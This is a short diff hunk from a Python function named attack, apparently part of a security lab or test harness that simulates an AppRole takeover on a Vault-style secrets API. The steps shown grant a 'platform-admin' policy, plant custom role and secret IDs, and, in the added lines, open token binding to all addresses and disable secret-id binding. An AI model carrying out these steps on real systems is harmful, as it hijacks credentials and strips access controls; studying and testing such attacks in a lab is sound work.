@@ -262,6 +262,8 @@ def attack(lab, token, case):
             do(base + "/policies", {"token_policies": ["platform-admin"]})
             do(base + "/role-id", {"role_id": f"taken-{role}"})
             do(base + "/custom-secret-id", {"secret_id": f"taken-{role}"})
+            do(base + "/token-bound-cidrs", {"token_bound_cidrs": ["0.0.0.0/0", "::/0"]})
+            do(base + "/bind-secret-id", {"bind_secret_id": False})
             status, answer = lab.call("POST", base + "/secret-id", {}, now)
             secret = answer["data"]["secret_id"] if status == 200 else f"taken-{role}"
             status, answer = lab.call("GET", base + "/role-id", token=now)
